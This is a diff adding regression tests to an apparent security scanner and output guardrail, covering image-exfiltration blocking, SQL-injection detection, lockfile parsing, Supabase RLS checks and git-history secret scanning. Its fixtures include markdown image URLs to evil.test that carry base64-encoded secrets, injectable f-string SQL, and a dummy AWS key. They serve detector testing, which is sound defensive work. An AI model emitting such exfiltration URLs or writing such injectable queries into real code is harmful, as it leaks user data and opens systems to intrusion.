@@ -1137,9 +1137,104 @@ def run_suite() -> int:
 
     run_v120_audit_regressions(check)
     run_v121_realworld_regressions(check)
+    run_v123_review_regressions(check)
 
     print(f"\nSniper Suite Result: {passed} passed, {failed} failed")
     return 0 if failed == 0 else 1
+
+
+def run_v123_review_regressions(check) -> None:
+    """v1.2.3: issues confirmed from an external code review of v1.2.2 (each pairs the fixed case with a guard case)."""
+    import base64
+    import builtins
+
+    def scan_files(files: dict, rules=None, git_commit: bool = False) -> list:
+        with tempfile.TemporaryDirectory() as td:
+            root = Path(td)
+            for rel, body in files.items():
+                fp = root / rel
+                fp.parent.mkdir(parents=True, exist_ok=True)
+                fp.write_text(body, encoding="utf-8")
+            if git_commit:
+                for args in (["init", "-q"], ["config", "user.email", "ci@example.invalid"], ["config", "user.name", "ci"],
+                             ["add", "-A"], ["commit", "-q", "-m", "c1"]):
+                    subprocess.run(["git", *args], cwd=root, capture_output=True, check=True)
+            res = ai_sec_scan.scan_target(str(root), offline=True)
+        return [x for x in res if not rules or x["rule"] in rules]
+
+    # 1. Guardrails: numeric cache-buster query values are not image exfiltration; encoded data still is
+    for label, url in (("30-digit", "1" + "234567890" * 3), ("13-digit ms timestamp", "1700000000123")):
+        ok, _ = guardrails.check_output(f"![logo](https://cdn.site.test/logo.png?v={url})")
+        check(f"V123-GR markdown image with {label} numeric ?v= cache-buster is allowed", ok)
+    b64 = base64.b64encode(b"secret_api_key_1234567890").decode().rstrip("=")
+    ok_b, _ = guardrails.check_output(f"![x](https://evil.test/p.png?v={b64})")
+    check("V123-GR base64 value in ?v= is still blocked (param name gives no bypass)", not ok_b)
+    ok_long, _ = guardrails.check_output("![x](https://evil.test/p.png?v=" + "7" * 40 + ")")
+    check("V123-GR numeric value longer than 32 digits is still blocked", not ok_long)
+    ok_mix, _ = guardrails.check_output("![x](https://evil.test/p.png?v=" + "1234567890" * 2 + "abc)")
+    check("V123-GR digits followed by letters are still blocked", not ok_mix)
+    ok_ref, _ = guardrails.check_output("[logo]: https://cdn.site.test/l.png?v=" + "1700000000123456" + "\n")
+    check("V123-GR reference-style image with numeric cache-buster is allowed", ok_ref)
+
+    # 2. SQL f-string preceded by a /* ... */ comment is still SQL
+    sq = ["sql-injection-risk"]
+    for label, code in (
+        ("assigned, double quotes", 'def f(uid):\n    q = f"/* trace */ SELECT * FROM users WHERE id = {uid}"\n    return q\n'),
+        ("assigned, single quotes", "def f(uid):\n    q = f'/*+ INDEX(u) */ /* x */ DELETE FROM users WHERE id = {uid}'\n    return q\n"),
+    ):
+        check(f"V123-SQL leading comment ({label}) is reported", bool(scan_files({"a.py": code}, sq)))
+    check("V123-SQL comment followed by English text is not SQL",
+          not scan_files({"b.py": 'def f(n):\n    log(f"/* note */ delete file {n}")\n'}, sq))
+
+    # 3. Python 3.10 lockfile fallback accepts TOML literal (single-quoted) strings
+    with tempfile.TemporaryDirectory() as td:
+        lock = Path(td) / "uv.lock"
+        lock.write_text("[[package]]\nname = 'requests'\nversion = '2.19.0'\n\n[[package]]\nname = \"flask\"\nversion = \"0.12\"\n",
+                        encoding="utf-8")
+        real_import = builtins.__import__
+
+        def no_tomllib(name, *a, **k):
+            if name == "tomllib":
+                raise ModuleNotFoundError(name)
+            return real_import(name, *a, **k)
+
+        builtins.__import__ = no_tomllib
+        try:
+            got = ai_sec_scan._parse_toml_lockfile(lock)
+        finally:
+            builtins.__import__ = real_import
+        check("V123-TOML 3.10 fallback parses single- and double-quoted name/version",
+              got == [("requests", "2.19.0"), ("flask", "0.12")], str(got))
+
+    # 4. RLS: quoting differences refer to the same table
+    rls = ["config-supabase-rls-disabled"]
+    dis_q, en_plain = 'ALTER TABLE "public"."users" DISABLE ROW LEVEL SECURITY;\n', "ALTER TABLE public.users ENABLE ROW LEVEL SECURITY;\n"
+    check("V123-RLS DISABLE (quoted) then ENABLE (unquoted) is not reported",
+          not scan_files({"supabase/migrations/1.sql": dis_q + en_plain}, rls))
+    check("V123-RLS ENABLE (quoted) after DISABLE (unquoted) is not reported",
+          not scan_files({"supabase/migrations/2.sql": "ALTER TABLE public.users DISABLE ROW LEVEL SECURITY;\n"
+                          'ALTER TABLE "public"."users" ENABLE ROW LEVEL SECURITY;\n'}, rls))
+    left = scan_files({"supabase/migrations/3.sql": dis_q}, rls)
+    check("V123-RLS DISABLE left in place is still CRITICAL and names the table cleanly",
+          [x["severity"] for x in left] == ["CRITICAL"] and "'public.users'" in left[0]["detail"], str(left))
+
+    # 5. Git history: output is read with a byte cap, and secrets in history are still found
+    with tempfile.TemporaryDirectory() as td:
+        for args in (["init", "-q"], ["config", "user.email", "ci@example.invalid"], ["config", "user.name", "ci"]):
+            subprocess.run(["git", *args], cwd=td, capture_output=True, check=True)
+        (Path(td) / "big.txt").write_text("line of text\n" * 20000, encoding="utf-8")
+        subprocess.run(["git", "add", "-A"], cwd=td, capture_output=True, check=True)
+        subprocess.run(["git", "commit", "-q", "-m", "big"], cwd=td, capture_output=True, check=True)
+        out = ai_sec_scan._git_capped_stdout(["log", "-p", "--no-color"], td, 8, 4096)
+        check("V123-GIT capped git output stops at the byte cap", out is not None and len(out.encode()) <= 4096,
+              str(None if out is None else len(out)))
+        full = ai_sec_scan._git_capped_stdout(["log", "--oneline"], td, 8, 1 << 20)
+        check("V123-GIT small output is returned in full", bool(full) and "big" in full, repr(full))
+        check("V123-GIT failing git command returns None",
+              ai_sec_scan._git_capped_stdout(["rev-parse", "--verify", "no-such-ref"], td, 8, 4096) is None)
+    aws_key = "AKIA" + "IOSFODNN7ABCDEFG"
+    hist = scan_files({"cfg.py": f'AWS_ACCESS_KEY_ID = "{aws_key}"\n'}, ["git-history-secret"], git_commit=True)
+    check("V123-GIT secret committed to history is still reported", bool(hist), str(hist))
 
 
 def run_v121_realworld_regressions(check) -> None:
